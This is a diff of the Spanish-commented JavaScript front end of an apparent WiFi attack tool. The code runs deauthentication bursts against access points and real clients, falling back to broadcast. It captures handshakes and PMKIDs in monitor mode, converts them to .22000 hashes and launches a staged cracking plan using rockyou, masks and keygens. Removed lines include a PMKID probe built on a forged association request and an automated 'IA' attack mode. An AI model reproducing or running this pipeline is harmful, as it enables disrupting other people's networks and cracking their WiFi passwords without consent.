   }))) return { success: false, message: 'bloqueado: objetivo sin BSSID válido', passes: 0 };
   // Un único stream de TX: nunca solapar ráfagas del cazador y del ataque IA.
   if (window._deauthRunning) {
@@ -3049,8 +2678,8 @@ window.iaDeauthBurst = async function (args) {
   // RT3070 sigue en netr28ux NO hay TX: se prepara UNA vez (netr28ux→WinUSB,
   // UAC; sin kick FIRMWARE(8)) y se re-verifica de verdad con usb_raw_status.
   let ust = await window.__invoke('usb_raw_status').catch(e => ({ success: false, message: String(e) }));
-  if (!useAicDeauth && !(ust && ust.success) && roles.dual && (window.IA_CONFIG ? window.IA_CONFIG.autoPrepareTx !== false : true)) {
-    if (await window.iaPrepareTx()) {
+  if (!useAicDeauth && !(ust && ust.success) && roles.dual && true) {
+    if (await window.prepareTx()) {
       ust = await window.__invoke('usb_raw_status').catch(e => ({ success: false, message: String(e) }));
     }
   }
@@ -3144,34 +2773,6 @@ window.iaDeauthBurst = async function (args) {
 // comando `wifi_probe_trigger` ya no está registrado en el backend. La vía
 // medida para un AP sin clientes es deauth a un cliente REAL o, con AIC8800D80,
 // `window.runAicHandshake` (aic_handshake: deauth + EAPOL + .22000 en 1 paso; crack = plan dirigido).
-
-// ── E0-25: provocar PMKID con Association Request fabricada (RT3070) ────────
-window.iaPmkidProbe = async function (args) {
-  const bssid = String(args.bssid || '').toUpperCase();
-  const ssid = String(args.ssid || '').trim();
-  const ch = parseInt(args.channel) || selectedChannel() || 11;
-  if (!bssid || !ssid) throw new Error('pmkid_probe sin BSSID/SSID');
-  const rep = await window.__invoke('detect_adapters');
-  const ad = window.uifipillPickRoles((rep && rep.adapters) || []).monitor;
-  if (!ad) throw new Error('sin adaptador monitor');
-  await window.__invoke('activate_monitor', { ifaceGuid: ad.guid, channel: ch });
-  await window.__invoke('set_monitor_channel', { ifaceGuid: ad.guid, channel: ch });
-  // Capturar ANTES de enviar la Association Request para no perder la respuesta.
-  const capPromise = window.__invoke('native_capture', { ifaceGuid: ad.guid, durationSecs: 12 });
-  await new Promise(r => setTimeout(r, 1200));
-  const tx = await window.__invoke('usb_raw_assoc', { ssid, bssid, channel: ch });
-  log('[pmkid] ' + (tx && tx.message || 'sin respuesta del TX'), (tx && tx.success) ? 'ok' : 'warn');
-  const cap = await capPromise;
-  if (!(cap && cap.success)) throw new Error('captura fallida');
-  const conv = await window.__invoke('convert_assoc_pmkid', { pcapPath: cap.output_file, ssid, bssid });
-  if (!(conv && conv.success)) throw new Error((conv && conv.message) || 'sin PMKID en la respuesta');
-  let total = 0;
-  try { const ins = await window.__invoke('inspect_hash', { hashPath: conv.output_file }); total = parseInt(ins && ins.total) || 0; } catch {}
-  return {
-    success: total > 0, output_file: conv.output_file, pcapng: cap.output_file, hashes: total,
-    message: '⚡ PMKID real (' + total + ') en ' + conv.output_file,
-  };
-};
 
 // Reclama el id ANTES de lanzar el ataque. Si ya hay otro en curso NO se pisa
 // currentAttackId: si se pisara, el attack-completed del ataque real no haría
@@ -4468,16 +4069,11 @@ window.simpleAttack = async function () {
     log('Hay una captura AIC en curso. Espera a que restaure la antena o pulsa Detener; no se lanza otra en paralelo.', 'warn');
     return;
   }
-  // E0-18: con el Modo IA activo, Atacar NO ejecuta el pipeline determinista.
-  // Es un modo exclusivo: si la IA falla, se informa y para (sin fallback).
-  // MEJORA: se redirige ANTES de pausa+PMF; `iaAttack` hace pausa+PMF una vez.
-  if (window._iaMode) return window.iaAttack();
 
   pauseHunterForAttack();
   // E0-20 fase 1 + D-19: registro de objetivo (sin avisos) + gate PMF antes de TX.
   // El registro definitivo ocurre tras resolver `bssid`, no con clic en red.
 
-  window.setIaStatus('IA: analizando objetivo…');
   if (!claimAttack('simple_attack')) return;
   window._simpleOrchestrating = true;
   setAttackRunning(true, 'Preparando ataque…');
@@ -4594,7 +4190,7 @@ window.simpleAttack = async function () {
           natGuid = ad.guid.trim();
           setStage(`Activando modo monitor (${ad.chipset || ad.name || 'adaptador'})…`, 22);
           try {
-            await window.iaConfirm('IA: activar monitor (iface ' + natGuid + ', canal ' + (ch || 'auto') + ') antes de capturar.');
+            await window.confirmStep('IA: activar monitor (iface ' + natGuid + ', canal ' + (ch || 'auto') + ') antes de capturar.');
 const m = await window.__invoke('activate_monitor', { ifaceGuid: natGuid, channel: ch || null });
             log(`[monitor] ${m && (m.message || JSON.stringify(m))}`, m && m.success ? 'ok' : 'warn');
             // activate_monitor deja el canal cacheado en CH1: fijarlo de verdad
@@ -4673,7 +4269,7 @@ const m = await window.__invoke('activate_monitor', { ifaceGuid: natGuid, channe
               log('[deauth-atacar] ' + ((cs && cs.message) || 'sin clientes') + ' → deauth BROADCAST (fallback).', 'warn');
             }
           } catch (e) { log('[deauth-atacar] detect_clients: ' + e + ' → broadcast', 'warn'); }
-          const burst = await window.iaDeauthBurst({ bssid, ssid, channel: ch, target_mac: targetMac, _hunter: false, sustained: false, watch_secs: 90 });
+          const burst = await window.deauthBurst({ bssid, ssid, channel: ch, target_mac: targetMac, _hunter: false, sustained: false, watch_secs: 90 });
           log('[deauth-atacar] ' + ((burst && burst.message) || 'sin resultado'), burst && burst.success ? 'ok' : 'warn');
           if (burst && burst.success && burst.output_file) {
             hashFile = burst.output_file;
@@ -4692,7 +4288,7 @@ const m = await window.__invoke('activate_monitor', { ifaceGuid: natGuid, channe
         setStage(`Capturando ${dur}s (CH ${ch || 'auto'}, pasivo)…`, 30);
         log(`[captura] native_capture ${dur}s · GUID ${natGuid} · CH ${ch || '?'} (requiere modo monitor; sin inyección en Npcap).`, 'info');
         try {
-          await window.iaConfirm('IA: capturar en ' + natGuid + ' durante ' + dur + 's (handshake/PMKID) — ¿ejecutar?');
+          await window.confirmStep('IA: capturar en ' + natGuid + ' durante ' + dur + 's (handshake/PMKID) — ¿ejecutar?');
 const cap = await window.__invoke('native_capture', { ifaceGuid: natGuid, durationSecs: dur });
           log(`[captura] ${cap.message} (packets=${cap.packets}, dlt=${cap.datalink} ${cap.datalink_name || ''})`, cap.success ? 'ok' : 'error');
           if (cap.success && cap.output_file) {
@@ -4746,7 +4342,7 @@ const cap = await window.__invoke('native_capture', { ifaceGuid: natGuid, durati
       log('[crack] Plan dirigido: keygen (si aplica) → diccionarios (objetivo + rockyou) → híbridos → máscaras (incl. patrón del SSID) → PCFG (visible pero fuera del plan automático: ~15 h orientativo, depende de la GPU) → candidatas detectadas → externo opcional. Se detiene en .cracked real y no repite etapas ya agotadas para este AP.', 'info');
       currentAttackId = 'crack_plan';
       try {
-        await window.iaConfirm('IA: lanzar crack plan en ' + hashFile + ' para ' + (ssid || bssid || 'objetivo') + ' (acción destructiva) — ¿ejecutar?');
+        await window.confirmStep('IA: lanzar crack plan en ' + hashFile + ' para ' + (ssid || bssid || 'objetivo') + ' (acción destructiva) — ¿ejecutar?');
 const r = await window.__invoke('crack_plan_run_bg', { hashFile, ssid: ssid || '', bssid: bssid || '', externalGenerator });
         log(`[crack] Plan en ejecución (${r.stages} etapas).`, 'info');
         const done = await waitForAttack('crack_plan');
@@ -4810,7 +4406,7 @@ const r = await window.__invoke('crack_plan_run_bg', { hashFile, ssid: ssid || '
         : (stopped
             ? '⏹ Ataque detenido.'
             // NO confundir con `[cazador-aic]`: este mensaje es del ataque manual
-            // (simpleAttack/iaAttack); el cazador automático sigue en `[cazador-aic]`.
+            // (simpleAttack); el cazador automático sigue en `[cazador-aic]`.
             : (window._aicHuntActive
                 ? 'Ataque manual finalizado; [cazador-aic] sigue en bucle (Detener para pararlo).'
                 : 'Ataque finalizado. Revisa los logs: captura/hash/candidatas determinan el resultado.')),
@@ -4836,7 +4432,6 @@ window.simplePwnagotchiKit = async function () {
 window.simpleStop = async function () {
   window._huntAllStop = true; // E0-29: corta también la caza masiva
   stopHunter('Detener');
-  window.setIaStatus('IA: deteniendo…');
   window._simpleStop = true;
   window._autoStop = true;
   log('Detener solicitado por el usuario.', 'warn');
@@ -5534,7 +5129,7 @@ async function invokeWslStream(cmd, args) {
   log(`>>> WSL2 (streaming): ${cmd} ${JSON.stringify(args)}`, 'info');
   setAttackRunning(true, 'WSL2: ' + cmd.replace('wsl_', '').replace('_stream', '') + ' en curso…');
   showProgress(true);
-  currentAttackId = cmd.replace(/_/g, '') + '_stream';
+  currentAttackId = cmd; // el id real que registra el backend (cancel_attack lo encuentra)
   const t0 = performance.now();
   try {
     const r = await window.__invoke(cmd, args);
